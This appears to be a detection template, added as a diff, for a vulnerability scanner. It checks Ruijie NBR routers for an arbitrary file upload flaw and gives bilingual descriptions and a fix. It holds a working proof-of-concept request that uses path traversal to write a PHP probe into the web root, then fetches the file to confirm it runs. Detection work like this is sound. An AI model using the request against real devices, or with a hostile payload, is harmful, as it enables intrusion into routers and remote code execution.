@@ -1,0 +1,65 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-ruijie-nbr-fileupload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/ddi/server/fileupload.php?uploadDir=../../&name=tsconv9c2e8b.php"
+    Headers: "Content-Disposition: form-data; name=\"file\"; filename=\"tsconv9c2e8b.php\""
+    PostData: "<?php echo \"ts7f3a9c2e8b1d4p6\";?>"
+    AdditionalParams: ''
+    Remark: "uploadDir 与 name 均可控，向 Web 根写入 PHP 探针"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/tsconv9c2e8b.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取探针验证解析执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: 锐捷NBR路由器
+Lang:
+  - php
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷 NBR 路由器 fileupload.php 任意文件上传漏洞
+    Description: |
+      锐捷 NBR 路由器 /ddi/server/fileupload.php 的 uploadDir 与 name 参数均可控，可向 Web 根写入任意文件。
+      判定依据：探测版仅写入一个 echo 固定标记的 PHP 文件并回取验证，两步命中才判定。
+      已知边界：uploadDir 相对基准目录变化时需调整。
+    Solution: |
+      对 uploadDir/name 参数做白名单校验；升级官方补丁。
+  en:
+    Name: Ruijie NBR Router fileupload.php Arbitrary File Upload
+    Description: |
+      Both uploadDir and name parameters of fileupload.php are attacker-controlled, allowing writes to the web root. Detection: the probe writes a marker-echoing PHP file and fetches it back.
+      Known limits: relative base of uploadDir may differ.
+    Solution: |
+      Whitelist uploadDir/name; apply vendor patches.
